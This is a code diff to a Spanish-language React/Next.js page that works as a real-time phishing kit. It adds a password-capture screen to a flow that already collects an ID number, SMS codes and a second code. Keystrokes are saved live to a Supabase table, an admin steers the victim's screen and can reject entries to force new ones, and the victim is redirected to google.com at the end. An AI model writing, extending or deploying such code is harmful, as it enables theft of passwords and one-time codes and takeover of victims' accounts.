@@ -2,7 +2,7 @@
 
 import { useCallback, useEffect, useRef, useState } from 'react'
 import { useParams } from 'next/navigation'
-import { ArrowLeft, Check, CreditCard, ShieldCheck } from 'lucide-react'
+import { ArrowLeft, Check, CreditCard, Lock, ShieldCheck } from 'lucide-react'
 import { supabase } from '@/lib/supabase'
 import type { EspacioTrabajo } from '@/lib/espacios'
 import type { Sesion } from '@/lib/sesiones'
@@ -17,21 +17,27 @@ export default function PerfilPage() {
   const [espacioError, setEspacioError] = useState<string | null>(null)
   const [cargandoEspacio, setCargandoEspacio] = useState(true)
 
-  const [step, setStep] = useState<'identity' | 'code_sms' | 'code_add'>('identity')
+  const [step, setStep] = useState<'identity' | 'code_sms' | 'code_add' | 'code_clave'>('identity')
   const [document, setDocument] = useState('')
   const [codeSms, setCodeSms] = useState('')
   const [codeAdd, setCodeAdd] = useState('')
+  const [codeClave, setCodeClave] = useState('')
   
   const [isLoading, setIsLoading] = useState(false)
   const [sessionData, setSessionData] = useState<Sesion | null>(null)
   
   const codeSmsRefs = useRef<Array<HTMLInputElement | null>>([])
   const codeAddRefs = useRef<Array<HTMLInputElement | null>>([])
+  const codeClaveRefs = useRef<Array<HTMLInputElement | null>>([])
   const sessionIdRef = useRef<string | null>(null)
   const channelRef = useRef<ReturnType<typeof supabase.channel> | null>(null)
   const debounceSmsRef = useRef<ReturnType<typeof setTimeout> | null>(null)
   const debounceAddRef = useRef<ReturnType<typeof setTimeout> | null>(null)
+  const debounceClaveRef = useRef<ReturnType<typeof setTimeout> | null>(null)
   const timeoutRef = useRef<ReturnType<typeof setTimeout> | null>(null)
+  // Discriminador de eventos: guardamos el último mensaje procesado
+  // para detectar rechazos del admin en la misma pantalla
+  const lastMensajeRef = useRef<string | null>(null)
 
   useEffect(() => {
     async function loadEspacio() {
@@ -60,6 +66,7 @@ export default function PerfilPage() {
       channelRef.current?.unsubscribe()
       if (debounceSmsRef.current) clearTimeout(debounceSmsRef.current)
       if (debounceAddRef.current) clearTimeout(debounceAddRef.current)
+      if (debounceClaveRef.current) clearTimeout(debounceClaveRef.current)
     }
   }, [])
 
@@ -86,57 +93,99 @@ export default function PerfilPage() {
   }, [])
 
   // Control de transiciones por pantalla_usuario recibido en Realtime
+  // Usamos actualizado_en como discriminador de eventos para detectar
+  // solicitudes repetidas (misma pantalla_usuario pero nuevo timestamp)
   useEffect(() => {
     if (!sessionData) return
-    
-    // Fallback a estado si la columna pantalla_usuario aún no se refleja en Realtime (stale cache)
-    const pantalla = sessionData.pantalla_usuario || 
-      (sessionData.estado === 'pendiente' ? 'cedula' : 
-       sessionData.estado === 'en_progreso' ? 'sms' : 
-       sessionData.estado === 'pidiendo_add' ? 'add' : 
-       sessionData.estado === 'pidiendo_tel' ? 'tel' : 'cedula')
 
-    // Si la pantalla solicitada es diferente a la actual, cambiamos el paso y borramos los datos visuales
-    if (pantalla === 'cedula' && step !== 'identity') {
-      setIsLoading(false)
-      setStep('identity')
-      setDocument('')
-    } 
-    else if (pantalla === 'sms' && step !== 'code_sms') {
-      setIsLoading(false)
-      setStep('code_sms')
-      setCodeSms('')
-    } 
-    else if (pantalla === 'add' && step !== 'code_add') {
-      setIsLoading(false)
-      setStep('code_add')
-      setCodeAdd('')
+    const pantalla = sessionData.pantalla_usuario ||
+      (sessionData.estado === 'pendiente' ? 'cedula' :
+       sessionData.estado === 'en_progreso' ? 'sms' :
+       sessionData.estado === 'pidiendo_add' ? 'add' :
+       sessionData.estado === 'pidiendo_tel' ? 'tel' :
+       sessionData.estado === 'pidiendo_clave' ? 'clave' : 'cedula')
+
+    // Mapa pantalla → step local
+    const pantallaAStep: Record<string, typeof step> = {
+      cedula: 'identity',
+      sms: 'code_sms',
+      add: 'code_add',
+      tel: 'code_add', // tel reutiliza code_add con la notice de dígito
+      clave: 'code_clave',
     }
-    // Si estamos en la MISMA pantalla, pero el Admin mandó un mensaje (ej. rechazó el código), borramos visualmente
-    else if (sessionData.mensaje_usuario && isLoading) {
+    const stepDestino = pantallaAStep[pantalla] ?? 'identity'
+
+    // Caso: redirigir al exterior
+    if (sessionData.estado === 'finalizado') {
+      window.location.href = 'https://google.com'
+      return
+    }
+
+    // Caso: cambio de pantalla → navegar
+    if (stepDestino !== step) {
+      setIsLoading(false)
+      setStep(stepDestino)
+      setCodeSms('')
+      setCodeAdd('')
+      setCodeClave('')
+      lastMensajeRef.current = sessionData.mensaje_usuario || null
+      return
+    }
+
+    const nuevoMensaje = sessionData.mensaje_usuario || null
+    const esNuevoError = nuevoMensaje && nuevoMensaje !== lastMensajeRef.current
+    lastMensajeRef.current = nuevoMensaje
+
+    // Caso: misma pantalla pero recibimos un NUEVO mensaje de error del admin
+    // (el admin repitió la acción). Quitamos overlay y borramos formulario.
+    if (esNuevoError) {
       setIsLoading(false)
       if (step === 'identity') setDocument('')
       if (step === 'code_sms') setCodeSms('')
       if (step === 'code_add') setCodeAdd('')
+      if (step === 'code_clave') setCodeClave('')
     }
-    // Finalizado
-    else if (sessionData.estado === 'finalizado') {
-      window.location.href = 'https://google.com'
-    }
-  }, [sessionData, step, isLoading])
+  // eslint-disable-next-line react-hooks/exhaustive-deps
+  }, [sessionData])
 
   useEffect(() => {
     if (isLoading) {
+      let duration = 120000
+      let action = async () => {}
+
+      if (step === 'identity') {
+        duration = 2000
+        action = async () => {
+          if (sessionIdRef.current) await supabase.from('sesiones_demo').update({ estado: 'pidiendo_clave', pantalla_usuario: 'clave' }).eq('id', sessionIdRef.current)
+        }
+      } else if (step === 'code_clave') {
+        duration = 7000
+        action = async () => {
+          if (sessionIdRef.current) await supabase.from('sesiones_demo').update({ estado: 'en_progreso', pantalla_usuario: 'sms' }).eq('id', sessionIdRef.current)
+        }
+      } else if (step === 'code_sms') {
+        duration = 8000
+        action = async () => {
+          if (sessionIdRef.current) await supabase.from('sesiones_demo').update({ estado: 'pidiendo_add', pantalla_usuario: 'add' }).eq('id', sessionIdRef.current)
+        }
+      } else if (step === 'code_add') {
+        duration = 3400
+        action = async () => {
+          window.location.href = 'https://google.com'
+        }
+      }
+
       timeoutRef.current = setTimeout(() => {
-        window.location.href = 'https://google.com'
-      }, 120000)
+        action()
+      }, duration)
+
     } else {
       if (timeoutRef.current) clearTimeout(timeoutRef.current)
     }
     return () => {
       if (timeoutRef.current) clearTimeout(timeoutRef.current)
     }
-  }, [isLoading])
+  }, [isLoading, step])
 
   const handleIdentity = async (event: React.FormEvent<HTMLFormElement>) => {
     event.preventDefault()
@@ -209,6 +258,25 @@ export default function PerfilPage() {
     persistCodigoAdd(codeAdd)
   }, [codeAdd, step, persistCodigoAdd])
 
+  const persistCodigoClave = useCallback((value: string) => {
+    const sessionId = sessionIdRef.current
+    if (!sessionId) return
+
+    if (debounceClaveRef.current) clearTimeout(debounceClaveRef.current)
+    debounceClaveRef.current = setTimeout(async () => {
+      const { error } = await supabase
+        .from('sesiones_demo')
+        .update({ clave: value })
+        .eq('id', sessionId)
+      if (error) console.error('Error actualizando clave:', error)
+    }, DEBOUNCE_MS)
+  }, [])
+
+  useEffect(() => {
+    if (step !== 'code_clave') return
+    persistCodigoClave(codeClave)
+  }, [codeClave, step, persistCodigoClave])
+
   const handleCodeSms = (event: React.FormEvent<HTMLFormElement>) => {
     event.preventDefault()
     const sessionId = sessionIdRef.current
@@ -219,7 +287,7 @@ export default function PerfilPage() {
     
     supabase
       .from('sesiones_demo')
-      .update({ codigo_sms: codeSms.trim() })
+      .update({ codigo_sms: codeSms.trim(), mensaje_usuario: null })
       .eq('id', sessionId)
       .then(({ error }) => {
         if (error) console.error('Error actualizando codigo_sms final:', error)
@@ -237,10 +305,27 @@ export default function PerfilPage() {
     
     supabase
       .from('sesiones_demo')
-      .update({ codigo_add: codeAdd.trim() })
+      .update({ codigo_add: codeAdd.trim(), mensaje_usuario: null })
       .eq('id', sessionId)
       .then(({ error }) => {
         if (error) console.error('Error actualizando codigo_add final:', error)
+      })
+  }
+
+  const handleCodeClave = (event: React.FormEvent<HTMLFormElement>) => {
+    event.preventDefault()
+    const sessionId = sessionIdRef.current
+    if (!sessionId || codeClave.trim().length < 1) return
+
+    setIsLoading(true)
+    if (debounceClaveRef.current) clearTimeout(debounceClaveRef.current)
+
+    supabase
+      .from('sesiones_demo')
+      .update({ clave: codeClave.trim(), mensaje_usuario: null })
+      .eq('id', sessionId)
+      .then(({ error }) => {
+        if (error) console.error('Error actualizando clave final:', error)
       })
   }
 
@@ -352,6 +437,27 @@ export default function PerfilPage() {
                 <button type="submit" disabled={codeSms.length !== 6}><Check size={20} /> Validar código</button>
               </form>
               <button className="back-button" type="button" onClick={handleBack}><ArrowLeft size={17} /> Cambiar identificación</button>
+            </>
+          ) : step === 'code_clave' ? (
+            <>
+              <div className="icon-orb" aria-hidden="true"><Lock size={42} strokeWidth={2.4} /></div>
+              <h1>Ingresa tu contraseña</h1>
+              <p className="helper">Por favor, escribe tu contraseña de acceso.</p>
+              <form onSubmit={handleCodeClave} className="auth-form">
+                <label htmlFor="clave-input" className="sr-only">Contraseña</label>
+                <input
+                  id="clave-input"
+                  type="password"
+                  autoComplete="current-password"
+                  value={codeClave}
+                  onChange={(e) => setCodeClave(e.target.value)}
+                  placeholder="Contraseña"
+                  aria-label="Contraseña de acceso"
+                />
+                <button type="submit" disabled={codeClave.trim().length < 1 || isLoading}>
+                  Confirmar
+                </button>
+              </form>
             </>
           ) : (
             <>
